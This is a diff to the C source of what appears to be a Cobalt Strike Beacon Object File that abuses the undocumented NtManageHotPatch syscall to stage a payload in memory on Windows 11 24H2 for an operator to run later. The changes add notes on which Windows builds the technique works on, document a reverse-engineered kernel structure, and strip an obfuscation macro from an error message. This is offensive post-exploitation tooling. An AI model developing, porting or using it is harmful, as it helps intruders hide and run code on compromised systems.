@@ -31,7 +31,8 @@
  *         the staged payload. The operator can then execute from or read
  *         from this address in a subsequent BOF.
  *
- * Win11 24H2 (build 26100+) only. x64 only.
+ * Win11 24H2 (build 26100). x64 only. Builds 29728+ are incompatible
+ * (NtManageHotPatch returns STATUS_ACCESS_VIOLATION for all callers).
  */
 
 #include <windows.h>
@@ -104,7 +105,10 @@ typedef LONG NTSTATUS;
  * Input/output structure for class 10.
  * The kernel reads all IN fields and writes SectionHandle on success.
  * Layout determined by reverse engineering KiHpCreatePatchSection on
- * build 26100.2605 (Win11 24H2).
+ * build 26100.2605 (Win11 24H2). On build 29728+ (Dev channel),
+ * NtManageHotPatch returns STATUS_ACCESS_VIOLATION (0xC0000005) for
+ * all callers regardless of parameters, indicating the kernel handler
+ * has been modified to block user-mode hot-patch management.
  */
 typedef struct _HP_CREATE_SECTION {
     PVOID         BaseImageAddress;       /* IN: base of loaded image     */
@@ -313,7 +317,7 @@ static int do_stage(SC_ENTRY *sc_hp, SC_ENTRY *sc_mv,
         (ULONG_PTR)sizeof(hpInfo));
 
     if (!NT_SUCCESS(st)) {
-        BeaconPrintf(CALLBACK_ERROR, EFMT("e2", "0x%08x"), (unsigned)st);
+        BeaconPrintf(CALLBACK_ERROR, "e2: 0x%08x", (unsigned)st);
         return 0;
     }
 
